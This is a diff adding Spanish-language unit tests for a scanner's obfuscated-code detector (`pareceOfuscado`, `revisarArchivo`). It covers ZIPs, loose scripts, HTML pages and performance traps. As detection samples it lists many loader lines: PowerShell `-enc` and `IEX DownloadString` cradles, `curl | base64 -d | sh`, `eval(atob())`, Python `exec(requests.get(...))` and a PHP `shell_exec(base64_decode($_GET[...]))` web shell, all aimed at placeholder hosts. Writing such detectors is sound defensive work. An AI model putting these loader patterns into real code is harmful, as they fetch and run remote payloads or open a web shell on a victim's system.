@@ -272,3 +272,123 @@ test('pareceOfuscado no se atasca con tramos que se quedan cortos', () => {
   assert.equal(pareceOfuscado(trampa + 'A'), false);
   assert.equal(pareceOfuscado('eval(' + 'A'.repeat(1500)), true);
 });
+
+// ---------------------------------------------------------------------------
+// Código escondido: las cinco formas de `pareceOfuscado`
+// ---------------------------------------------------------------------------
+
+/** El comando de un cargador de PowerShell, como lo codifica `-EncodedCommand`: UTF-16LE en base64. */
+const comandoCodificado = Buffer.from("IEX (New-Object Net.WebClient).DownloadString('https://ejemplo.invalid/a.ps1')", 'utf16le').toString('base64');
+
+test('pareceOfuscado: las cinco formas salen sospechosas', () => {
+  const casos: [string, string][] = [
+    // 1. PowerShell con el comando codificado.
+    ['powershell -enc', `powershell.exe -NoP -W Hidden -enc ${comandoCodificado}`],
+    ['-EncodedCommand entre comillas', `Start-Process pwsh -ArgumentList "-EncodedCommand '${comandoCodificado}'"`],
+    ['-e abreviado', `& pwsh -e ${comandoCodificado}`],
+    // 2. Se descifra y se pasa a otro programa o a una shell.
+    ['Node: child_process', `const { execSync } = require('child_process');\nexecSync(Buffer.from(carga, 'base64').toString());`],
+    ['Buffer.from con un paréntesis dentro', `require("child_process").exec(Buffer.from(c.slice(2), "hex").toString())`],
+    ['Python: subprocess', 'import base64, subprocess\nsubprocess.run(base64.b64decode(p), shell=True)'],
+    ['PHP: shell_exec', '<?php echo shell_exec(base64_decode($_GET["c"])); ?>'],
+    ['PowerShell: Start-Process', 'Start-Process -FilePath ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p)))'],
+    ['shell: base64 -d | bash', 'echo "ZWNobyBob2xhCg==" | base64 -d | bash'],
+    ['shell: con un gunzip y sudo', 'printf %s "$P" | base64 --decode | gunzip | sudo sh'],
+    // 3. Se ejecuta lo que se descifra.
+    ['eval(atob())', 'eval(atob(datos))'],
+    ['new Function con hex', 'new Function(Buffer.from(s, "hex").toString())()'],
+    ['Python: exec', 'import base64\nexec(base64.b64decode(p))'],
+    ['PHP: eval(gzinflate())', '<?php eval(gzinflate(base64_decode($x))); ?>'],
+    ['PHP: assert con variable', '<?php $f = str_rot13($x); assert($f); ?>'],
+    ['PHP: create_function', '<?php $g = create_function("", base64_decode($c)); $g(); ?>'],
+    ['PowerShell: iex', 'iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p)))'],
+    ['shell: eval "$(…)"', 'eval "$(echo "$P" | base64 -d)"'],
+    // 4. Se ejecuta lo que se baja de internet.
+    ['axios y eval', "const r = await axios.get('https://api.ejemplo.invalid/config');\neval(r.data);"],
+    ['fetch y new Function', 'fetch(u).then((r) => r.text()).then((t) => new Function(t)())'],
+    ['Python: requests y exec', 'import requests\nexec(requests.get(URL).text)'],
+    ['Python: urlopen y exec', 'from urllib.request import urlopen\nexec(urlopen(u).read())'],
+    ['PowerShell: DownloadString e IEX', "IEX (New-Object Net.WebClient).DownloadString('https://ejemplo.invalid/a')"],
+    ['PowerShell: iwr | iex', 'iwr https://ejemplo.invalid/a | iex'],
+    ['shell: eval "$(curl)"', 'eval "$(curl -fsSL https://ejemplo.invalid/i.sh)"'],
+    // 5. Se ejecuta junto a un bloque enorme o una línea de miles de caracteres.
+    ['eval y un bloque de base64', `var k = "${'QUJD'.repeat(500)}";\neval(decodificar(k));`],
+    ['exec y una línea enorme', `exec(cargar())\nx = [${'1,'.repeat(3000)}]`],
+  ];
+  for (const [nombre, codigo] of casos) assert.equal(pareceOfuscado(codigo), true, nombre);
+});
+
+test('pareceOfuscado: el código normal que se le parece sale limpio', () => {
+  const casos: [string, string][] = [
+    // `.exec` de una expresión regular, aunque al lado se descifre algo.
+    ['regex con .exec', 'const crudo = atob(cadena);\nconst m = /^data:([^;]+);/.exec(crudo);\nwhile ((m2 = re.exec(s)) !== null) cuenta++;'],
+    ['fetch sin eval', "const r = await fetch('/api/datos');\nconst json = await r.json();\nsetDatos(json);"],
+    [
+      'spawn de git, con un toString("base64") al lado',
+      "import { spawn } from 'node:child_process';\nconst huella = Buffer.from(salida).toString('base64');\nspawn('git', ['log', '--oneline'], { stdio: 'inherit' });",
+    ],
+    ['sed -e largo', `#!/bin/sh\nsed -e 's/${'abc/'.repeat(80)}g' entrada.txt > salida.txt`],
+    ['cursor.execute de Python', 'token = base64.b64decode(t)\ncursor.execute("SELECT * FROM usuarios WHERE token = %s", (token,))'],
+    ['toString("base64") codifica', 'eval("1+1");\nconst b = Buffer.from(imagen).toString("base64");'],
+    ['un eval lejos de lo que se descifra', `const d = atob(x);\n${'// relleno\n'.repeat(60)}eval("1+1");`],
+    ['curl en un script de instalación', '#!/bin/sh\ncurl -fsSL https://ejemplo.invalid/app.tar.gz -o app.tar.gz\ntar xzf app.tar.gz'],
+  ];
+  for (const [nombre, codigo] of casos) assert.equal(pareceOfuscado(codigo), false, nombre);
+});
+
+test('código escondido: dentro de un ZIP se miran más extensiones, y los scripts antes que las páginas', async () => {
+  const cargador = 'eval(atob(datos))';
+  for (const ext of ['sh', 'bash', 'zsh', 'ps1', 'psm1', 'php', 'phtml', 'rb', 'pl', 'bat', 'cmd', 'vbs', 'jsx', 'tsx', 'mts', 'cts', 'html', 'htm', 'svg']) {
+    const r = await revisarArchivo('repo.zip', zip([{ nombre: `repo/x.${ext}`, datos: cargador, comprimir: true }]));
+    assert.ok(r.motivos.some((m) => m.codigo === 'codigoOfuscado' && m.detalle === `repo/x.${ext}`), ext);
+  }
+  // 250 iconos delante no gastan el cupo de 200 antes de llegar al .js.
+  const iconos = Array.from({ length: 250 }, (_, i) => ({ nombre: `repo/iconos/i${i}.svg`, datos: '<svg xmlns="http://www.w3.org/2000/svg"/>' }));
+  const conIconos = zip([...iconos, { nombre: 'repo/src/config.js', datos: cargador }]);
+  assert.deepEqual((await revisarArchivo('repo.zip', conIconos)).motivos, [{ codigo: 'codigoOfuscado', detalle: 'repo/src/config.js' }]);
+});
+
+test('código escondido: un script o una página que llega suelto también se lee', async () => {
+  const sh = await revisarArchivo('instalar.sh', t('#!/bin/sh\ncurl -fsSL https://ejemplo.invalid/x | base64 -d | sh\n'));
+  assert.deepEqual(sh.motivos, [{ codigo: 'script' }, { codigo: 'codigoOfuscado', detalle: 'instalar.sh' }]);
+
+  const pagina = await revisarArchivo('factura.html', t('<html><script>fetch(u).then((r) => r.text()).then((t) => eval(t))</script></html>'));
+  assert.deepEqual(pagina.motivos, [{ codigo: 'paginaConCodigo' }, { codigo: 'codigoOfuscado', detalle: 'factura.html' }]);
+
+  const ps1 = await revisarArchivo('carpeta/arreglo.ps1', t(`powershell -enc ${comandoCodificado}`));
+  assert.ok(ps1.motivos.some((m) => m.codigo === 'codigoOfuscado' && m.detalle === 'arreglo.ps1'));
+
+  // Sin nada escondido, un script es solo un script.
+  assert.deepEqual((await revisarArchivo('build.sh', t('#!/bin/sh\nnpm ci && npm run build\n'))).motivos, [{ codigo: 'script' }]);
+  // Y un texto o un JSON no se leen como código.
+  assert.equal((await revisarArchivo('notas.txt', t('eval(atob(x))'))).veredicto, 'limpio');
+});
+
+test('código escondido: nada se atasca con archivos hechos para atascarlo', async () => {
+  const kb = (s: string, n = 400) => s.repeat(Math.ceil((n * 1024) / s.length));
+  const trampas: [string, string][] = [
+    ['Buffer.from sin segundo argumento', kb(`Buffer.from(${'x'.repeat(299)}\n`)],
+    ['Buffer.from con paréntesis', kb(`Buffer.from(${'(a)'.repeat(120)}\n`)],
+    ['Buffer.from con un paréntesis sin cerrar', kb(`Buffer.from((${'a'.repeat(200)}\n`)],
+    ['base64 -d con tuberías que no llegan a sh', kb(`base64 -d ${'x'.repeat(199)}|${'y'.repeat(199)}|${'z'.repeat(199)}|w\n`)],
+    ['-e con bloques que se quedan cortos', 'powershell\n' + kb(`-enc ${'A'.repeat(99)} `)],
+    ['muchos eval y muchos fetch, lejos', kb('eval(', 200) + ' '.repeat(1000) + kb('fetch(', 200)],
+    ['eval y atob alternos, a 501 caracteres', kb(`eval(${' '.repeat(500)}x${' '.repeat(1)}`, 200) + kb(`atob(${' '.repeat(600)}`, 200)],
+    ['iex sueltos', kb('iex ')],
+    ['eval "$ sin cerrar', kb('eval "$')],
+    ['requests. sin método', kb('requests.')],
+    ['assert( sin variable', kb('assert(   ')],
+    ['-e sin powershell', kb(`-e ${'A'.repeat(99)} `)],
+  ];
+  for (const [nombre, trampa] of trampas) {
+    const desde = performance.now();
+    pareceOfuscado(trampa);
+    const ms = performance.now() - desde;
+    assert.ok(ms < 1500, `${nombre}: ${Math.round(ms)} ms`);
+  }
+  // Y suelto, por la revisión entera: 5 MB es lo más que se lee.
+  const grande = t(`#!/bin/sh\n${kb(`base64 -d ${'x'.repeat(199)}|${'y'.repeat(199)}|`, 5 * 1024)}`);
+  const desde = performance.now();
+  await revisarArchivo('grande.sh', grande);
+  assert.ok(performance.now() - desde < 3000, `5 MB: ${Math.round(performance.now() - desde)} ms`);
+});
